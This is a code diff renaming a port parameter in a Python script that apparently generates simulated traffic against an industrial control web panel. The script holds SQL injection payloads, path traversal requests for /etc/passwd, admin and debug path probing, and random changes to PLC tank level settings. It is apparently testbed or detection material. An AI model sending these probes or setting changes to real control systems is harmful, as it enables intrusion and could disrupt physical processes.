@@ -3,20 +3,20 @@ import random
 import requests
 
 
-def build_base_url(host_ip: str, web_port: int) -> str:
-    return f"http://{host_ip}:{web_port}"
+def build_base_url(host_ip: str, http_port: int) -> str:
+    return f"http://{host_ip}:{http_port}"
 
 
 def login(
     session: requests.Session,
     host_ip: str,
-    web_port: int,
+    http_port: int,
     credentials: list[dict],
 ) -> bool:
     for credential in credentials:
         try:
             response = session.post(
-                f"{build_base_url(host_ip, web_port)}/login",
+                f"{build_base_url(host_ip, http_port)}/login",
                 data={
                     "username": credential["username"],
                     "password": credential["password"],
@@ -33,10 +33,10 @@ def login(
     return False
 
 
-def visit_login_page(host_ip: str, web_port: int) -> None:
+def visit_login_page(host_ip: str, http_port: int) -> None:
     try:
         requests.get(
-            f"{build_base_url(host_ip, web_port)}/login",
+            f"{build_base_url(host_ip, http_port)}/login",
             timeout=5,
         )
     except requests.RequestException:
@@ -45,15 +45,15 @@ def visit_login_page(host_ip: str, web_port: int) -> None:
 
 def visit_dashboard(
     host_ip: str,
-    web_port: int,
+    http_port: int,
     credentials: list[dict],
 ) -> None:
     session = requests.Session()
-    login(session, host_ip, web_port, credentials)
+    login(session, host_ip, http_port, credentials)
 
     try:
         session.get(
-            f"{build_base_url(host_ip, web_port)}/",
+            f"{build_base_url(host_ip, http_port)}/",
             timeout=5,
         )
     except requests.RequestException:
@@ -62,22 +62,22 @@ def visit_dashboard(
 
 def visit_tank_api(
     host_ip: str,
-    web_port: int,
+    http_port: int,
     credentials: list[dict],
 ) -> None:
     session = requests.Session()
-    login(session, host_ip, web_port, credentials)
+    login(session, host_ip, http_port, credentials)
 
     try:
         session.get(
-            f"{build_base_url(host_ip, web_port)}/api/tanks",
+            f"{build_base_url(host_ip, http_port)}/api/tanks",
             timeout=5,
         )
     except requests.RequestException:
         pass
 
 
-def probe_invalid_page(host_ip: str, web_port: int) -> None:
+def probe_invalid_page(host_ip: str, http_port: int) -> None:
     path = random.choice([
         "/admin",
         "/config",
@@ -90,14 +90,14 @@ def probe_invalid_page(host_ip: str, web_port: int) -> None:
 
     try:
         requests.get(
-            f"{build_base_url(host_ip, web_port)}{path}",
+            f"{build_base_url(host_ip, http_port)}{path}",
             timeout=5,
         )
     except requests.RequestException:
         pass
 
 
-def probe_sql_login(host_ip: str, web_port: int) -> None:
+def probe_sql_login(host_ip: str, http_port: int) -> None:
     payloads = [
         "' OR '1'='1",
         "admin' --",
@@ -107,7 +107,7 @@ def probe_sql_login(host_ip: str, web_port: int) -> None:
     for payload in payloads:
         try:
             requests.post(
-                f"{build_base_url(host_ip, web_port)}/login",
+                f"{build_base_url(host_ip, http_port)}/login",
                 data={
                     "username": payload,
                     "password": payload,
@@ -121,16 +121,16 @@ def probe_sql_login(host_ip: str, web_port: int) -> None:
 
 def probe_sql_parameters(
     host_ip: str,
-    web_port: int,
+    http_port: int,
     plc_id: str,
     credentials: list[dict],
 ) -> None:
     session = requests.Session()
-    login(session, host_ip, web_port, credentials)
+    login(session, host_ip, http_port, credentials)
 
     try:
         session.post(
-            f"{build_base_url(host_ip, web_port)}/plcs/{plc_id}/parameters",
+            f"{build_base_url(host_ip, http_port)}/plcs/{plc_id}/parameters",
             data={
                 "min_level": "' OR 1=1 --",
                 "max_level": "100",
@@ -142,7 +142,7 @@ def probe_sql_parameters(
         pass
 
 
-def probe_path_traversal(host_ip: str, web_port: int) -> None:
+def probe_path_traversal(host_ip: str, http_port: int) -> None:
     paths = [
         "/../../etc/passwd",
         "/static/../../etc/passwd",
@@ -152,14 +152,14 @@ def probe_path_traversal(host_ip: str, web_port: int) -> None:
     for path in paths:
         try:
             requests.get(
-                f"{build_base_url(host_ip, web_port)}{path}",
+                f"{build_base_url(host_ip, http_port)}{path}",
                 timeout=5,
             )
         except requests.RequestException:
             pass
 
 
-def probe_debug_paths(host_ip: str, web_port: int) -> None:
+def probe_debug_paths(host_ip: str, http_port: int) -> None:
     paths = [
         "/debug",
         "/admin",
@@ -172,7 +172,7 @@ def probe_debug_paths(host_ip: str, web_port: int) -> None:
     for path in paths:
         try:
             requests.get(
-                f"{build_base_url(host_ip, web_port)}{path}",
+                f"{build_base_url(host_ip, http_port)}{path}",
                 timeout=5,
             )
         except requests.RequestException:
@@ -181,13 +181,13 @@ def probe_debug_paths(host_ip: str, web_port: int) -> None:
 
 def change_parameters(
     host_ip: str,
-    web_port: int,
+    http_port: int,
     plc_id: str,
     credentials: list[dict],
 ) -> bool:
     session = requests.Session()
 
-    if not login(session, host_ip, web_port, credentials):
+    if not login(session, host_ip, http_port, credentials):
         return False
 
     min_level = random.randint(10, 40)
@@ -195,7 +195,7 @@ def change_parameters(
 
     try:
         response = session.post(
-            f"{build_base_url(host_ip, web_port)}/plcs/{plc_id}/parameters",
+            f"{build_base_url(host_ip, http_port)}/plcs/{plc_id}/parameters",
             data={
                 "min_level": min_level,
                 "max_level": max_level,
